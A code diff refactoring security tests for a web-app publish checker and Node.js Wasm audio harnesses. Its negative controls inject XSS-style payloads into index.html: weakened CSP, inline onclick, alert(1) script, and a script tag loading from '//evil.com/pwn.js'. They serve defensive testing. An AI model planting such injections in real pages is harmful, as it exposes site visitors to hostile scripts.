@@ -53,6 +53,16 @@
     (assert-true (s/contains comb needle) (cat label ": expected diagnostic '" needle "', got:\n" comb))
     0))
 
+;; Mutate a fresh copy of index.html and re-pin it so publish checks reach the policy under test.
+(def- expect-html-publish-fail ((root str) (sdir str) (dir str) (old str) (new str) (needle str) (label str)) -> i64 (!fs !fs-ro !exec)
+  (clone-dir sdir dir)
+  (let* ((path (sh/path-join dir "index.html"))
+         (original (read-file path))
+         (changed (replace-once original old new)))
+    (write-file path changed)
+    (repin-asset-manifest dir "index.html" original changed)
+    (expect-publish-fail root dir needle label)))
+
 ;; Test build_studio.aln, publish_pages.aln positive gate, and 8 security/CLI negative controls.
 (def- test-studio-build-and-publish ((root str) (tdir str) (sdir str)) -> i64 (!io !fs !fs-ro !exec)
   (let* ((rb (run-script root "examples/audio_rt/studio/build_studio.aln" (list "--out-dir" sdir)))
@@ -78,16 +88,9 @@
          (b-sym (run-script root "examples/audio_rt/studio/build_studio.aln" (list "--out-dir" sym-out)))
          (_8 (assert-true (fx= (at b-sym 0) 1) "build_studio must refuse symlinked --out-dir")))
     ;; Negative 1: commented-out strong CSP + weak active CSP with 'unsafe-inline'
-    (let* ((d1 (sh/path-join tdir "neg_csp"))
-           (_c (clone-dir sdir d1))
-           (hp (sh/path-join d1 "index.html"))
-           (h0 (read-file hp))
-           (strong "<meta http-equiv=\"Content-Security-Policy\" content=\"default-src 'none'; script-src 'self' 'wasm-unsafe-eval'; style-src 'self'; connect-src 'self'; img-src 'self' data:; worker-src 'self'; base-uri 'none'; form-action 'none'\">")
-           (weak (cat "<!-- " strong " -->\n  <meta http-equiv=\"Content-Security-Policy\" content=\"default-src 'self' 'unsafe-inline'\">"))
-           (h1 (replace-once h0 strong weak)))
-      (write-file hp h1)
-      (repin-asset-manifest d1 "index.html" h0 h1)
-      (expect-publish-fail root d1 "unsafe-inline" "commented-out CSP bypass"))
+    (let* ((strong "<meta http-equiv=\"Content-Security-Policy\" content=\"default-src 'none'; script-src 'self' 'wasm-unsafe-eval'; style-src 'self'; connect-src 'self'; img-src 'self' data:; worker-src 'self'; base-uri 'none'; form-action 'none'\">")
+           (weak (cat "<!-- " strong " -->\n  <meta http-equiv=\"Content-Security-Policy\" content=\"default-src 'self' 'unsafe-inline'\">")))
+      (expect-html-publish-fail root sdir (sh/path-join tdir "neg_csp") strong weak "unsafe-inline" "commented-out CSP bypass"))
     ;; Negative 2: stray extra file in output dir
     (let* ((d2 (sh/path-join tdir "neg_stray"))
            (_c (clone-dir sdir d2)))
@@ -110,82 +113,42 @@
       (write-file wp (cat w0 "X"))
       (expect-publish-fail root d4 "byte mismatch" "tampered wasm binary"))
     ;; Negative 5: forbidden frame-ancestors directive in <meta> CSP
-    (let* ((d5 (sh/path-join tdir "neg_fa"))
-           (_c (clone-dir sdir d5))
-           (hp (sh/path-join d5 "index.html"))
-           (h0 (read-file hp))
-           (h1 (replace-once h0 "form-action 'none'" "form-action 'none'; frame-ancestors 'none'")))
-      (write-file hp h1)
-      (repin-asset-manifest d5 "index.html" h0 h1)
-      (expect-publish-fail root d5 "frame-ancestors" "forbidden frame-ancestors in meta CSP"))
+    (expect-html-publish-fail root sdir (sh/path-join tdir "neg_fa")
+      "form-action 'none'" "form-action 'none'; frame-ancestors 'none'"
+      "frame-ancestors" "forbidden frame-ancestors in meta CSP")
     ;; Negative 6: forbidden inline onclick= handler & style= attribute
-    (let* ((d6 (sh/path-join tdir "neg_on"))
-           (_c (clone-dir sdir d6))
-           (hp (sh/path-join d6 "index.html"))
-           (h0 (read-file hp))
-           (h1 (replace-once h0 "id=\"btn-start\"" "id=\"btn-start\" onclick=\"x()\"")))
-      (write-file hp h1)
-      (repin-asset-manifest d6 "index.html" h0 h1)
-      (expect-publish-fail root d6 "event handler" "forbidden onclick= handler"))
+    (expect-html-publish-fail root sdir (sh/path-join tdir "neg_on")
+      "id=\"btn-start\"" "id=\"btn-start\" onclick=\"x()\""
+      "event handler" "forbidden onclick= handler")
     ;; Negative 7: forbidden inline <script> body
-    (let* ((d7 (sh/path-join tdir "neg_sc"))
-           (_c (clone-dir sdir d7))
-           (hp (sh/path-join d7 "index.html"))
-           (h0 (read-file hp))
-           (h1 (replace-once h0 "</body>" "<script src=\"./studio_app.mjs\">alert(1)</script></body>")))
-      (write-file hp h1)
-      (repin-asset-manifest d7 "index.html" h0 h1)
-      (expect-publish-fail root d7 "inline <script>" "forbidden inline script body"))
+    (expect-html-publish-fail root sdir (sh/path-join tdir "neg_sc")
+      "</body>" "<script src=\"./studio_app.mjs\">alert(1)</script></body>"
+      "inline <script>" "forbidden inline script body")
     (print "[OK] studio_test: build_studio + publish_pages positive & 11 negative controls PASSED")
     0))
 
 ;; Additional adversarial HTML5/CSP/CLI security controls for publish_pages.aln and emit_kernel.aln.
 (def- test-studio-adversarial-controls ((root str) (tdir str) (sdir str)) -> i64 (!io !fs !fs-ro !exec)
   ;; Negative 8: HTML5 slash-attribute separator bypass (`<button id="btn-start" / onclick="x()">`)
-  (let* ((d8 (sh/path-join tdir "neg_slash_on"))
-         (_c (clone-dir sdir d8))
-         (hp (sh/path-join d8 "index.html"))
-         (h0 (read-file hp))
-         (h1 (replace-once h0 "id=\"btn-start\"" "id=\"btn-start\" / onclick=\"x()\"")))
-    (write-file hp h1)
-    (repin-asset-manifest d8 "index.html" h0 h1)
-    (expect-publish-fail root d8 "event handler" "HTML5 slash-separated onclick= bypass"))
+  (expect-html-publish-fail root sdir (sh/path-join tdir "neg_slash_on")
+    "id=\"btn-start\"" "id=\"btn-start\" / onclick=\"x()\""
+    "event handler" "HTML5 slash-separated onclick= bypass")
   ;; Negative 9: inline `<style>` tag bypass
-  (let* ((d9 (sh/path-join tdir "neg_style_tag"))
-         (_c (clone-dir sdir d9))
-         (hp (sh/path-join d9 "index.html"))
-         (h0 (read-file hp))
-         (h1 (replace-once h0 "</head>" "<style>body{background:red}</style></head>")))
-    (write-file hp h1)
-    (repin-asset-manifest d9 "index.html" h0 h1)
-    (expect-publish-fail root d9 "forbidden <style>" "inline <style> tag bypass"))
+  (expect-html-publish-fail root sdir (sh/path-join tdir "neg_style_tag")
+    "</head>" "<style>body{background:red}</style></head>"
+    "forbidden <style>" "inline <style> tag bypass")
   ;; Negative 10: protocol-relative external `<script src="//evil.com/pwn.js">`
-  (let* ((d10 (sh/path-join tdir "neg_proto_rel"))
-         (_c (clone-dir sdir d10))
-         (hp (sh/path-join d10 "index.html"))
-         (h0 (read-file hp))
-         (h1 (replace-once h0 "</body>" "<script src=\"//evil.com/pwn.js\"></script></body>")))
-    (write-file hp h1)
-    (repin-asset-manifest d10 "index.html" h0 h1)
-    (expect-publish-fail root d10 "protocol-relative" "protocol-relative script URL bypass"))
+  (expect-html-publish-fail root sdir (sh/path-join tdir "neg_proto_rel")
+    "</body>" "<script src=\"//evil.com/pwn.js\"></script></body>"
+    "protocol-relative" "protocol-relative script URL bypass")
   ;; Negative 11: extra injected CSP directive (`script-src-elem data: blob:`)
-  (let* ((d11 (sh/path-join tdir "neg_extra_csp"))
-         (_c (clone-dir sdir d11))
-         (hp (sh/path-join d11 "index.html"))
-         (h0 (read-file hp))
-         (h1 (replace-once h0 "form-action 'none'" "form-action 'none'; script-src-elem data: blob:")))
-    (write-file hp h1)
-    (repin-asset-manifest d11 "index.html" h0 h1)
-    (expect-publish-fail root d11 "exact 8 allowed directives" "extra CSP directive injection"))
+  (expect-html-publish-fail root sdir (sh/path-join tdir "neg_extra_csp")
+    "form-action 'none'" "form-action 'none'; script-src-elem data: blob:"
+    "exact 8 allowed directives" "extra CSP directive injection")
   ;; Negative 12: duplicate CSP token bypassing set equality (`script-src 'self' 'self'`)
-  (let* ((d12 (sh/path-join tdir "neg_dup_csp"))
-         (_c (clone-dir sdir d12))
-         (hp (sh/path-join d12 "index.html"))
-         (h0 (read-file hp))
-         (h1 (replace-once h0 "script-src 'self' 'wasm-unsafe-eval'" "script-src 'self' 'self'")))
-    (write-file hp h1)
-    (repin-asset-manifest d12 "index.html" h0 h1)
-    (expect-publish-fail root d12 "CSP script-src" "duplicate CSP token bypass"))
+  (expect-html-publish-fail root sdir (sh/path-join tdir "neg_dup_csp")
+    "script-src 'self' 'wasm-unsafe-eval'" "script-src 'self' 'self'"
+    "CSP script-src" "duplicate CSP token bypass")
   ;; Negative 13: non-hex 64-char `--expected-manifest-sha` MUST exit 2
   (let* ((bad-sha "zzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzz")
          (r-sha (run-script root "examples/audio_rt/studio/publish_pages.aln"
@@ -444,41 +407,44 @@
     "       'studio_worker must fail closed in order on all invalid inputs: ' + JSON.stringify(workerReplies));\n"
     "console.log('[OK] studio_node_harness: all 19 built Studio wasm32 modules verified in shared & unshared modes');\n"))
 
-;; Run the real Node.js Studio harness plus web_worklet_browser.aln --studio-dir self-check and live browser run ([SKIP] without a headless browser).
-(def- test-studio-node-and-browser ((root str) (tdir str) (sdir str)) -> i64 (!io !fs !fs-ro !exec)
+;; Run a Node.js module and return its diagnostic-checked stdout.
+(def- run-node-harness ((node str) (src str) (label str)) -> str (!io !exec)
+  (let* ((r (sh/exec-cmd (list node "--input-type=module" "-") src))
+         (out (s/trim (at r 1))))
+    (if (not (equal out "")) (print out) nil)
+    (assert-true (fx= (at r 0) 0) (cat label " failed:\n" out "\n" (s/trim (at r 2))))
+    out))
+
+;; Run the real Node.js Studio harness and both modes of the browser runner.
+(def- test-studio-node-and-browser ((root str) (sdir str)) -> i64 (!io !fs-ro !exec)
   (if-some (node-bin (sh/which "node"))
-    (if (equal node-bin "")
-      (progn (print "[SKIP] studio_test: node not found on PATH for Studio JS/Wasm harness") 0)
-      (let* ((hp (sh/path-join tdir "studio_verify.mjs"))
-             (_w (write-file hp (studio-node-harness-src sdir)))
-             (r1 (sh/exec-cmd (list node-bin hp) ""))
-             (o1 (s/trim (at r1 1)))
-             (e1 (s/trim (at r1 2))))
-        (if (not (equal o1 "")) (print o1) nil)
-        (assert-true (fx= (at r1 0) 0) (cat "studio_node_harness failed:\n" o1 "\n" e1))
-        (assert-true (s/contains o1 "all 19 built Studio wasm32 modules verified")
-                     "studio_node_harness missing pass marker")
-        (let* ((ar (sh/path-join root "build/alien-run"))
-               (lib-d (sh/path-join root "lib"))
-               (br (sh/path-join root "tests/audio_rt/web_worklet_browser.aln"))
-               (r2 (sh/exec-cmd (list ar "--lib-dir" lib-d br "--studio-dir" sdir "--self-check") ""))
-               (o2 (s/trim (at r2 1)))
-               (e2 (s/trim (at r2 2))))
-          (if (not (equal o2 "")) (print o2) nil)
-          (assert-true (fx= (at r2 0) 0) (cat "web_worklet_browser --studio-dir --self-check failed:\n" o2 "\n" e2))
-          (let* ((r3 (sh/exec-cmd (list ar "--lib-dir" lib-d br "--studio-dir" sdir) ""))
-                 (o3 (s/trim (at r3 1)))
-                 (e3 (s/trim (at r3 2))))
-            (if (not (equal o3 "")) (print o3) nil)
-            (assert-true (fx= (at r3 0) 0) (cat "web_worklet_browser --studio-dir live browser failed:\n" o3 "\n" e3))
-            0))))
+    (let ((out (run-node-harness node-bin (studio-node-harness-src sdir) "studio_node_harness")))
+      (assert-true (s/contains out "all 19 built Studio wasm32 modules verified")
+                   "studio_node_harness missing pass marker")
+      (let* ((ar (sh/path-join root "build/alien-run"))
+             (lib-d (sh/path-join root "lib"))
+             (br (sh/path-join root "tests/audio_rt/web_worklet_browser.aln"))
+             (r2 (sh/exec-cmd (list ar "--lib-dir" lib-d br "--studio-dir" sdir "--self-check") ""))
+             (o2 (s/trim (at r2 1)))
+             (e2 (s/trim (at r2 2))))
+        (if (not (equal o2 "")) (print o2) nil)
+        (assert-true (fx= (at r2 0) 0) (cat "web_worklet_browser --studio-dir --self-check failed:\n" o2 "\n" e2))
+        (let* ((r3 (sh/exec-cmd (list ar "--lib-dir" lib-d br "--studio-dir" sdir) ""))
+               (o3 (s/trim (at r3 1)))
+               (e3 (s/trim (at r3 2))))
+          (if (not (equal o3 "")) (print o3) nil)
+          (assert-true (fx= (at r3 0) 0) (cat "web_worklet_browser --studio-dir live browser failed:\n" o3 "\n" e3)))))
     (progn (print "[SKIP] studio_test: node not found on PATH for Studio JS/Wasm harness") 0)))
+
+;; Common imports and assertion diagnostic for the Wasm verification modules.
+(def- wasm-node-prelude () -> str
+  (cat "import fs from 'node:fs';\n"
+       "const assert = (c, m) => { if (!c) throw new Error('ASSERT FAIL: ' + m); };\n"))
 
 ;; Emit the Node.js verification harness for `examples/audio_rt/studio/audio_export_wasm.aln`.
 (def- audio-export-node-src ((wasm-path str) (wav-out str) (flac-out str) (multi-flac-out str)) -> str
   (cat
-    "import fs from 'node:fs';\n"
-    "const assert = (c, m) => { if (!c) throw new Error('ASSERT FAIL: ' + m); };\n"
+    (wasm-node-prelude)
     "const mod = new WebAssembly.Module(fs.readFileSync(\"" (mf/json-escape wasm-path) "\"));\n"
     "assert(fs.statSync(\"" (mf/json-escape wasm-path) "\").size <= 76800, 'audio_export.wasm size ratchet <= 75 KB');\n"
     "assert(WebAssembly.Module.imports(mod).length === 0, 'audio_export.wasm must have 0 imports');\n"
@@ -550,46 +516,37 @@
         (i64-vec-set (i64-vec-set dst (fxshl f 1) l) (fx+ (fxshl f 1) 1) r)))))
 
 ;; Compile `examples/audio_rt/studio/audio_export_wasm.aln` to Wasm32 and verify WAV/FLAC round-trip & 30s limits.
-(def- test-audio-export-wasm ((root str) (tdir str)) -> i64 (!io !fs !fs-ro !exec)
+(def- test-audio-export-wasm ((root str) (tdir str)) -> i64 (!io !fs-ro !exec)
   (if-some (node-bin (sh/which "node"))
-    (if (equal node-bin "")
-      (progn (print "[SKIP] studio_test: node not found on PATH for audio_export_wasm check") 0)
-      (let* ((wp (sh/path-join tdir "audio_export.wasm"))
-             (wo (sh/path-join tdir "export_ext.wav"))
-             (fo (sh/path-join tdir "export_ext.flac"))
-             (mfo (sh/path-join tdir "export_multi.flac"))
-             (rc (sh/exec-in-dir root nil
-                   (list (sh/path-join root "build/alien") "--target" "wasm32-web" "--lib" "-O1"
-                         "--wasm-compact" "--wasm-strip" "--wasm-no-eh" "--lib-dir" (sh/path-join root "lib")
-                         "--file" (sh/path-join root "examples/audio_rt/studio/audio_export_wasm.aln")
-                         "--out-obj" wp)
-                   ""))
-             (_1 (assert-true (fx= (at rc 0) 0) (cat "audio_export_wasm build failed:\n" (at rc 1) (at rc 2))))
-             (hp (sh/path-join tdir "audio_export_verify.mjs"))
-             (_w (write-file hp (audio-export-node-src wp wo fo mfo)))
-             (rn (sh/exec-cmd (list node-bin hp) ""))
-             (on (s/trim (at rn 1)))
-             (en (s/trim (at rn 2))))
-        (if (not (equal on "")) (print on) nil)
-        (assert-true (fx= (at rn 0) 0) (cat "audio_export_wasm harness failed:\n" on "\n" en))
-        (let* ((exp-s (i64-vec-from-list (list -32768 32767 0 -1 1 16384 -16384 12345 -12345 32767 -32768 0 100 -100 200 -200)))
-               (exp-p (match (pcm/pcm-int 48000 2 16 exp-s) ((res/Ok p) p) ((res/Err e) (error e))))
-               (exp-ms (build-multi-flac-pcm 0 5000 (i64-vec-make 10000 0)))
-               (exp-mp (match (pcm/pcm-int 48000 2 16 exp-ms) ((res/Ok p) p) ((res/Err e) (error e))))
-               (dec-w (match (wav/wav-decode (read-file wo)) ((res/Ok p) p) ((res/Err e) (error (cat "wav-decode: " e)))))
-               (dec-f (match (flac/flac-decode (read-file fo)) ((res/Ok p) p) ((res/Err e) (error (cat "flac-decode: " e)))))
-               (dec-mf (match (flac/flac-decode (read-file mfo)) ((res/Ok p) p) ((res/Err e) (error (cat "multi flac-decode: " e))))))
-          (assert-true (pcm/pcm-equal dec-w exp-p) "Wasm32 exported WAV failed bit-exact pcm-equal round-trip")
-          (assert-true (pcm/pcm-equal dec-f exp-p) "Wasm32 exported FLAC failed bit-exact pcm-equal round-trip")
-          (assert-true (pcm/pcm-equal dec-mf exp-mp) "Wasm32 exported multi-frame FLAC failed bit-exact pcm-equal round-trip")
-          0)))
+    (let* ((wp (sh/path-join tdir "audio_export.wasm"))
+           (wo (sh/path-join tdir "export_ext.wav"))
+           (fo (sh/path-join tdir "export_ext.flac"))
+           (mfo (sh/path-join tdir "export_multi.flac"))
+           (rc (sh/exec-in-dir root nil
+                 (list (sh/path-join root "build/alien") "--target" "wasm32-web" "--lib" "-O1"
+                       "--wasm-compact" "--wasm-strip" "--wasm-no-eh" "--lib-dir" (sh/path-join root "lib")
+                       "--file" (sh/path-join root "examples/audio_rt/studio/audio_export_wasm.aln")
+                       "--out-obj" wp)
+                 ""))
+           (_1 (assert-true (fx= (at rc 0) 0) (cat "audio_export_wasm build failed:\n" (at rc 1) (at rc 2)))))
+      (run-node-harness node-bin (audio-export-node-src wp wo fo mfo) "audio_export_wasm harness")
+      (let* ((exp-s (i64-vec-from-list (list -32768 32767 0 -1 1 16384 -16384 12345 -12345 32767 -32768 0 100 -100 200 -200)))
+             (exp-p (match (pcm/pcm-int 48000 2 16 exp-s) ((res/Ok p) p) ((res/Err e) (error e))))
+             (exp-ms (build-multi-flac-pcm 0 5000 (i64-vec-make 10000 0)))
+             (exp-mp (match (pcm/pcm-int 48000 2 16 exp-ms) ((res/Ok p) p) ((res/Err e) (error e))))
+             (dec-w (match (wav/wav-decode (read-file wo)) ((res/Ok p) p) ((res/Err e) (error (cat "wav-decode: " e)))))
+             (dec-f (match (flac/flac-decode (read-file fo)) ((res/Ok p) p) ((res/Err e) (error (cat "flac-decode: " e)))))
+             (dec-mf (match (flac/flac-decode (read-file mfo)) ((res/Ok p) p) ((res/Err e) (error (cat "multi flac-decode: " e))))))
+        (assert-true (pcm/pcm-equal dec-w exp-p) "Wasm32 exported WAV failed bit-exact pcm-equal round-trip")
+        (assert-true (pcm/pcm-equal dec-f exp-p) "Wasm32 exported FLAC failed bit-exact pcm-equal round-trip")
+        (assert-true (pcm/pcm-equal dec-mf exp-mp) "Wasm32 exported multi-frame FLAC failed bit-exact pcm-equal round-trip")
+        0))
     (progn (print "[SKIP] studio_test: node not found on PATH for audio_export_wasm check") 0)))
 
 ;; Emit the Node.js verification harness for `examples/audio_rt/studio/opus_audition_wasm.aln`.
 (def- opus-audition-node-src ((wasm-path str)) -> str
   (cat
-    "import fs from 'node:fs';\n"
-    "const assert = (c, m) => { if (!c) throw new Error('ASSERT FAIL: ' + m); };\n"
+    (wasm-node-prelude)
     "const raw = fs.readFileSync(\"" (mf/json-escape wasm-path) "\");\n"
     "assert(raw.length <= 266240, 'opus_audition.wasm size ratchet <= 260 KB, got ' + raw.length);\n"
     "const mod = new WebAssembly.Module(raw);\n"
@@ -648,29 +605,20 @@
     "console.log('[OK] opus_audition_wasm: 0-import Wasm32 CELT-FB mono+stereo, 50-frame steady heap & <=260KB ratchet verified');\n"))
 
 ;; Verify the built `opus_audition.wasm` in `sdir` live in Node.js.
-(def- test-opus-audition-wasm ((tdir str) (sdir str)) -> i64 (!io !fs !fs-ro !exec)
+(def- test-opus-audition-wasm ((sdir str)) -> i64 (!io !fs-ro !exec)
   (if-some (node-bin (sh/which "node"))
-    (if (equal node-bin "")
-      (progn (print "[SKIP] studio_test: node not found on PATH for opus_audition_wasm check") 0)
-      (let* ((wp (sh/path-join sdir "opus_audition.wasm"))
-             (hp (sh/path-join tdir "opus_audition_verify.mjs"))
-             (_w (write-file hp (opus-audition-node-src wp)))
-             (rn (sh/exec-cmd (list node-bin hp) ""))
-             (on (s/trim (at rn 1)))
-             (en (s/trim (at rn 2))))
-        (if (not (equal on "")) (print on) nil)
-        (assert-true (fx= (at rn 0) 0) (cat "opus_audition_wasm harness failed:\n" on "\n" en))
-        0))
+    (progn
+      (run-node-harness node-bin (opus-audition-node-src (sh/path-join sdir "opus_audition.wasm")) "opus_audition_wasm harness")
+      0)
     (progn (print "[SKIP] studio_test: node not found on PATH for opus_audition_wasm check") 0)))
 
 ;; Emit Part 1 of the Node.js verification harness: Wasm span guards & differential DSP parity.
 (def- studio-core-dsp-node-src ((sdir str)) -> str
   (cat
-    "import fs from 'node:fs';\n"
+    (wasm-node-prelude)
     "import path from 'node:path';\n"
     "import vm from 'node:vm';\n"
     "import { pathToFileURL } from 'node:url';\n"
-    "const assert = (c, m) => { if (!c) throw new Error('ASSERT FAIL: ' + m); };\n"
     "const throws = (fn, m) => { let ok = false; try { fn(); } catch { ok = true; } assert(ok, m); };\n"
     "const rejects = async (fn, m) => { let ok = false; try { await fn(); } catch { ok = true; } assert(ok, m); };\n"
     "const sdir = \"" (mf/json-escape sdir) "\";\n"
@@ -886,19 +834,12 @@
     "console.log('[OK] studio_control_plan: param/ramp/note/meter parity + page bindings + routing table verified');\n"))
 
 ;; Verify the built `studio_core.wasm` and `studio_app.mjs` contracts live in Node.js.
-(def- test-studio-core-wasm ((tdir str) (sdir str)) -> i64 (!io !fs !fs-ro !exec)
+(def- test-studio-core-wasm ((sdir str)) -> i64 (!io !fs-ro !exec)
   (if-some (node-bin (sh/which "node"))
-    (if (equal node-bin "")
-      (progn (print "[SKIP] studio_test: node not found on PATH for studio_core_wasm check") 0)
-      (let* ((hp (sh/path-join tdir "studio_core_verify.mjs"))
-             (_w (write-file hp (cat (studio-core-dsp-node-src sdir) (studio-core-resilience-node-src)
-                                 (studio-control-plan-node-src))))
-             (rn (sh/exec-cmd (list node-bin hp) ""))
-             (on (s/trim (at rn 1)))
-             (en (s/trim (at rn 2))))
-        (if (not (equal on "")) (print on) nil)
-        (assert-true (fx= (at rn 0) 0) (cat "studio_core_wasm harness failed:\n" on "\n" en))
-        0))
+    (progn
+      (run-node-harness node-bin (cat (studio-core-dsp-node-src sdir) (studio-core-resilience-node-src)
+                                   (studio-control-plan-node-src)) "studio_core_wasm harness")
+      0)
     (progn (print "[SKIP] studio_test: node not found on PATH for studio_core_wasm check") 0)))
 
 ;; Run all Studio and CLI test suites inside an isolated temporary directory.
@@ -906,9 +847,9 @@
   (let ((sdir (sh/path-join tdir "studio_pages")))
     (test-studio-build-and-publish root tdir sdir)
     (test-studio-adversarial-controls root tdir sdir)
-    (test-studio-node-and-browser root tdir sdir)
-    (test-studio-core-wasm tdir sdir)
-    (test-opus-audition-wasm tdir sdir)
+    (test-studio-node-and-browser root sdir)
+    (test-studio-core-wasm sdir)
+    (test-opus-audition-wasm sdir)
     (test-audio-export-wasm root tdir)
     (test-emit-kernel root tdir)
     (print "[PASS] studio_test: ALL Studio build/publish/Wasm19/CoreWasm/ExportWasm/OpusWasm/CSP/CLI/x64 gates PASSED")
